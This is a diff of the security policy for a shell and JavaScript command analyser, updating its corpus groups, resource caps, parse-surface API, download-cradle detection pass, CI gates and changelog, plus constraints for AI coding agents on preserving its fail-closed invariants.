+- Add cases to `testdata/corpus/*.json` with a valid group — one of the nine
   `corpus.Group*` constants (`guardfall`, `destructive`, `benign`, `ps`,
-  `resolution`, `external_malicious`, `external_benign`) — and a class `A`–`E`
+  `resolution`, `degradation`, `external_malicious`, `external_benign`,
+  `cradle`) — and a class `A`–`E`
   for GuardFall; never weaken a case to make a gate pass. New analysis behaviour
   ships with its own corpus document, as the JavaScript work did
   ([testdata/corpus/guardfall_js.json](testdata/corpus/guardfall_js.json),
@@ -812,17 +878,21 @@ repository:
    `os.UserHomeDir`, the process environment, the host locale), or
    dynamic/config-driven rule loading to the analysis path. Inputs are the
    embedded knowledge base, argv, stdin, and — for the JavaScript models only —
-   the caller-supplied `api.JavaScriptContext{Home, Cwd}`; output is the report.
+   the caller-supplied `api.JavaScriptContext{Home, Cwd}`; output is the report
+   or the parse `Surface`.
    The parse-budget wall clock is the one sanctioned host dependency, and it may
    only push a result *toward* ⊤, never toward a benign verdict.
 
 3. **No weakening of the ⊤ / no-silent-miss invariant.** Do not make any stage
    return "no effect" for input it did not fully understand; unanalysable
    constructs MUST degrade to ⊤ (CodeExec over the any-target scope) with a
-   `reason`. Never fail open.
+   `reason`. Never fail open. The parse surface mirrors this: unparseable shell
+   source MUST degrade to `Surface.Top` with `Surface.Reason`, never to an
+   empty or partial `Surface`.
 
 4. **No removal or bypass of resource bounds.** Do not delete, raise, or route
-   around the step budget, function/alias/record caps, or the parse timeout, and
+   around the step budget, function/alias/record caps, the nested-payload cap
+   (`maxPayloadDepth` 4), or the parse timeout, and
    do not introduce an unbounded loop, recursion, or expansion. The one
    sanctioned build-conditional budget is the race build's disabled PowerShell
    wall clock, which trades a host-speed-dependent deadline for the tree-sitter
@@ -836,7 +906,10 @@ repository:
    [ADR-0022](specs/decisions/0022-parse-budget-trip-tolerant-tests.md)), the
    `-race` step, `go vet`, `gofmt`, `go mod verify`, `govulncheck`, `deadcode`,
    the documentation hygiene gate, the CLI smoke test
-   ([`cmd/flowsh/smoke_test.go`](cmd/flowsh/smoke_test.go)), or the fuzz targets
+   ([`cmd/flowsh/smoke_test.go`](cmd/flowsh/smoke_test.go)), the parse-surface
+   golden fixture
+   ([`front/bash/testdata/surface.golden.json`](front/bash/testdata/surface.golden.json),
+   [`api/parse_test.go`](api/parse_test.go)), or the fuzz targets
    (`FuzzBind`, `bash.FuzzParse`, `ps.FuzzParse`, `js.FuzzAnalyze`) — including
    their adversarial seed corpora, which run as part of an ordinary
    `go test ./...`. Never reclassify a real miss as benign, delete a fuzz seed,
@@ -914,7 +987,7 @@ repository:
 
 | File | Purpose |
 | ---- | ------- |
-| [.github/workflows/ci.yml](.github/workflows/ci.yml) | CI gate (matrix: `ubuntu-latest`, `windows-latest`, `macos-15`; `timeout-minutes: 20`): `gofmt`, `go build`, `go vet`, `go mod verify`, `govulncheck` (every runner — the scanner resolves the call graph per `GOOS`/`GOARCH`), `golangci-lint`, `deadcode -test`, docs hygiene (no unresolved placeholder marker in [SECURITY.md](SECURITY.md); every relative link resolves; the `flowsh/vN` tag in the live docs matches `analysis.ToolVersion`), corpus + latency/recall/determinism tests (incl. the CLI smoke test [`cmd/flowsh/smoke_test.go`](cmd/flowsh/smoke_test.go) and the fuzz seed corpora), bench smoke, `go test -race` (Linux only); pins `permissions: contents: read`. |
+| [.github/workflows/ci.yml](.github/workflows/ci.yml) | CI gate (matrix: `ubuntu-latest`, `windows-latest`, `macos-15`; `timeout-minutes: 20`): `gofmt`, `go build`, `go vet`, `go mod verify`, `govulncheck` (every runner — the scanner resolves the call graph per `GOOS`/`GOARCH`), `golangci-lint`, `deadcode -test`, docs hygiene (no unresolved placeholder marker in [SECURITY.md](SECURITY.md); every relative link resolves; the `flowsh/vN` tag in the live docs matches `analysis.ToolVersion`), corpus + latency/recall/determinism tests (incl. the CLI smoke test [`cmd/flowsh/smoke_test.go`](cmd/flowsh/smoke_test.go), the parse-surface golden fixture, and the fuzz seed corpora), bench smoke, `go test -race` (Linux only), the `actions pinned to commit SHA` supply-chain step; pins `permissions: contents: read`. |
 | [.github/workflows/release.yml](.github/workflows/release.yml) | Release pipeline, triggered by a `vX.Y.Z` tag: validates the tag shape, re-runs `go mod verify`, `govulncheck`, `go vet` and the test gates on the tagged commit, then GoReleaser publishes a GitHub Release (OS/arch archives + `checksums.txt`); a second job attests SLSA build provenance (`actions/attest-build-provenance`). Least privilege: the workflow pins `permissions: contents: read` and widens per job (`contents: write` to publish; `id-token`/`attestations` to attest). |
 | [.goreleaser.yaml](.goreleaser.yaml) | GoReleaser release configuration: the four-target cross-build matrix (linux/amd64, linux/arm64, darwin/arm64, windows/amd64) built with `CGO_ENABLED=0` and `-trimpath`, the `-ldflags` build stamp (`main.buildVersion`), archive naming, SHA-256 `checksums.txt` and changelog generation. The build is deliberately reproducible — no build date or commit hash is injected and `mod_timestamp` is pinned to the commit time — so one tag yields byte-identical archives and therefore stable checksums. |
 | [.golangci.yml](.golangci.yml) | The pinned `golangci-lint` (v2 schema) configuration the CI lint step enforces: `errcheck`, `govet`, `ineffassign`, `staticcheck`, `unused` and `misspell`, plus the `gofmt`/`goimports` formatters. `max-issues-per-linter` and `max-same-issues` are `0`, so no finding is hidden behind a per-linter reporting cap. |
@@ -925,10 +998,12 @@ repository:
 | [bind/js.go](bind/js.go), [bind/js_options.go](bind/js_options.go), [bind/js_path.go](bind/js_path.go) | The JavaScript model binder: evaluated-identity lookup, typed option selectors, and offline POSIX path computation — no host filesystem, environment, cwd, or module code is consulted. |
 | [internal/analysis/javascript.go](internal/analysis/javascript.go) | JavaScript report assembly, the `maxJSMetadata` 1,024-item cap per metadata collection, and the `Charge` hook that spends budget on caller-supplied context before a model materialises. |
 | Fuzz targets — [bind/fuzz_test.go](bind/fuzz_test.go), [front/bash/normalize_test.go](front/bash/normalize_test.go), [tests/ps/fuzz_test.go](tests/ps/fuzz_test.go), [front/js/analyze_test.go](front/js/analyze_test.go) | Panic-freedom and the ⊤/no-silent-miss contract over arbitrary input, with adversarial seed corpora (malformed trivia, NUL/control bytes, deep nesting, huge pipelines) that run under a plain `go test ./...`. |
-| [engine/testdata/latency_baseline.json](engine/testdata/latency_baseline.json) | The pinned per-host latency budget, recall-miss baseline and corpus size; the gate fails on a size mismatch, so the corpus can neither shrink nor grow silently. |
-| [testdata/corpus/](testdata/corpus) | Conformance corpus (GuardFall A–E, destructive, benign, PS, resolution, external malicious/benign — see [testdata/corpus/README.md](testdata/corpus/README.md)) — the no-silent-miss gate. |
+| [engine/testdata/latency_baseline.json](engine/testdata/latency_baseline.json) | The pinned per-host latency budget, recall-miss baseline and corpus size (currently **697 cases**, across nine groups); the gate fails on a size mismatch, so the corpus can neither shrink nor grow silently. |
+| [testdata/corpus/](testdata/corpus) | Conformance corpus — the nine `corpus.Group*` groups (GuardFall A–E, destructive, benign, PS, resolution, degradation, external malicious/benign, and download-cradle cases); 697 cases, the no-silent-miss gate (see [testdata/corpus/README.md](testdata/corpus/README.md)). |
+| [api/parse.go](api/parse.go), [internal/analysis/parse.go](internal/analysis/parse.go), [front/bash/surface.go](front/bash/surface.go) | The public parse surface (`api.Parse`, `SurfaceVersion` `parse-surface/v1`): the quote-provenanced structural view of untrusted shell source, sharing the bounded, panic-recovering parser path and degrading unparseable input to `Surface.Top` with a reason. |
+| [internal/analysis/download_cradle.go](internal/analysis/download_cradle.go) | The cross-command download-then-run cradle pass: links an `FSWrite` carrying `FlowIngest` to a later execution of the same path (`FlowCradle` sink), order-aware, derivation-driven, and refusing a `||` failure branch or unknown branch view. |
 | [AGENTS.md](AGENTS.md) | Instructions for AI coding agents; points to this policy. |
-| [specs/](specs) | System specifications and ADRs that fix the invariants this policy protects — notably [specs/architecture/conservatism.md](specs/architecture/conservatism.md) (the ⊤ contract), [specs/architecture/layers.md](specs/architecture/layers.md) (the one-way import graph), [specs/contracts/report-json.md](specs/contracts/report-json.md) (the frozen report envelope), the two most security-dense domain contracts ([specs/domains/javascript-filesystem.md](specs/domains/javascript-filesystem.md), [specs/domains/bash-frontend/wrappers.md](specs/domains/bash-frontend/wrappers.md)), and [specs/decisions/](specs/decisions) — ADR-0003 conservative ⊤, ADR-0006 bounded abstract execution, ADR-0012/0013 the parse budgets, ADR-0019 the determinism gate's parse-budget tolerance, ADR-0020 the JavaScript filesystem slice, ADR-0022 the parse-budget tolerance shared by the parse and corpus suites. |
+| [specs/](specs) | System specifications and ADRs that fix the invariants this policy protects — notably [specs/architecture/conservatism.md](specs/architecture/conservatism.md) (the ⊤ contract), [specs/architecture/layers.md](specs/architecture/layers.md) (the one-way import graph), [specs/contracts/report-json.md](specs/contracts/report-json.md) (the frozen report envelope), the two most security-dense domain contracts ([specs/domains/javascript-filesystem.md](specs/domains/javascript-filesystem.md), [specs/domains/bash-frontend/wrappers.md](specs/domains/bash-frontend/wrappers.md)), and [specs/decisions/](specs/decisions) — ADR-0003 conservative ⊤, ADR-0006 bounded abstract execution, ADR-0012/0013 the parse budgets, ADR-0019 the determinism gate's parse-budget tolerance, ADR-0020 the JavaScript filesystem slice, ADR-0021 the public parse surface, ADR-0022 the parse-budget tolerance shared by the parse and corpus suites. |
 
 ---
 
@@ -952,3 +1027,4 @@ repository:
 | 2026-11-08 | @v0lka  | Re-verified every claim in this policy against the working tree and brought it level with the post-`v0.7.0` work. **Attack surface:** recorded the `--explain`/`--why`, `--version` and `-h`/`--help` flags, flag-order independence, the four-code exit contract, and the deliberate absence of any `--file`/path flag (the CLI cannot become an arbitrary-file-read primitive); documented `api.JavaScriptContext{Home, Cwd}` / `Options.JavaScript` as a caller-supplied analysis input plus `api.Langs`/`api.Bool` and the remaining re-exported types; extended the JavaScript entry to the module-resolution seam and the YAML-backed model binder (`front/js/modules.go`, `bind/js.go`, `bind/js_options.go`, `bind/js_path.go`, `kb/js.go`, `kb/js_decode.go`). **Known risks:** four new accepted trade-offs — JavaScript callback models report the outer filesystem effect *plus* canonical ⊤; JavaScript effect targets are emitted verbatim without shell operand filtering or PATH/basename normalisation; JavaScript path resolution uses an abstract home (`/root`) and unknown cwd rather than host state; host-assumed `$HOME`/`$USER` defaults are treated as unknown so a `case` arm is never pruned. **Enforceability:** the no-runtime-I/O rule is now stated as a checkable import property (no analysis-path package imports `os`; `os/exec`, `syscall`, `unsafe`, `plugin` and `net/http` are imported nowhere; the single `net` import is `net.ParseIP` used as an address grammar). **Bounds:** added the JavaScript filesystem-model caps (`bind.jsMaxPathBytes` 65536, the 4,096-byte evidence truncation, `maxJSMetadata` 1024, `validJSName` ≤128 bytes, `maxJSConstant` ±2^53) and `bind.maxAliasDepth` 32 to the named-limits list. **Gates:** documented the four fuzz targets (`FuzzBind`, `bash.FuzzParse`, `ps.FuzzParse`, `js.FuzzAnalyze`) and their adversarial seed corpora as part of an ordinary `go test ./...`, named the recall/determinism gates, and recorded the docs-hygiene gate's third check (the `flowsh/vN` tag in the live docs must match `analysis.ToolVersion`). **Rules:** two new ⊤/no-silent-miss constraints — never prune analysis on a host-assumed value, and keep canonical comparable keys injective (`CommandCall.identity()` is a dedup gate, so a collision silently drops a report entry); output-encoding rules extended to the why-trace and to verbatim JavaScript targets; `policy.New`'s fail-closed construction recorded (rejects `Allow` for `unknown`/`conservative`, copies its rule maps, nil/zero denies) alongside the redacted `Decision` codes. **Agentic:** ASI06 now names the exactly-two memoised objects and requires the JavaScript context to stay per-call; ASI09 separates precision from completeness. **Reference data:** new configuration-table rows for `kb/js.go`/`kb/js_decode.go`, `bind/js*.go`, `internal/analysis/javascript.go`, the fuzz targets and `engine/testdata/latency_baseline.json`, an expanded `specs/` row, and a Supported-Versions note that the frozen contract tags did not move for the unreleased work |
 | 2026-11-08 | @v0lka  | `v0.8.0` release cut: supported-version table moved to `v0.8.x`, with `v0.7.x` marked unsupported per this policy's own rule that only the most recent minor line receives security fixes; the "ahead of the last tag" caveat replaced by a statement that the policy now describes the `v0.8.0` release, while keeping the warning that the frozen contract tags did not move between `v0.7.0` and `v0.8.0`, so a report envelope cannot distinguish the two builds even though they can report different effects for the same input |
 | 2026-12-14 | @v0lka  | Documented the public parse surface: added `api.Parse`, `api.ErrParseUnsupportedLang` and the parse-surface types (`Surface`, `Variant`, `Segment`, `Field`, `RedirectOp`, `ShellPayload`, `QuoteKind`, `QuoteState`, `QuoteStepper`) to the Library API inventory and the attack surface, reworded the interpretation rule to permit a `Surface` (parse) output beside the `Report` (analysis), and noted the parse path is the same bounded, panic-recovering, no-execution parser path |
+| 2026-12-15 | @v0lka  | Repository-wide update to the `v0.10.0` release: moved the supported-version table to `v0.10.x`/`v0.9.x` and described the `v0.9.2`→`v0.10.0` delta; recorded the public parse surface (`api.Parse`, `SurfaceVersion` `parse-surface/v1`) as an asset, output and independently versioned contract; enumerated all nine corpus groups and the 697-case pin; documented `maxPayloadDepth` 4, shell `-c` recursion, SSH remote-command handling, the download-cradle pass and the bounded package-manager exemption as attack-surface/architecture facts and accepted trade-offs; added the workflow-action SHA-pinning supply-chain rule; extended the AI-agent hard constraints and configuration table accordingly |
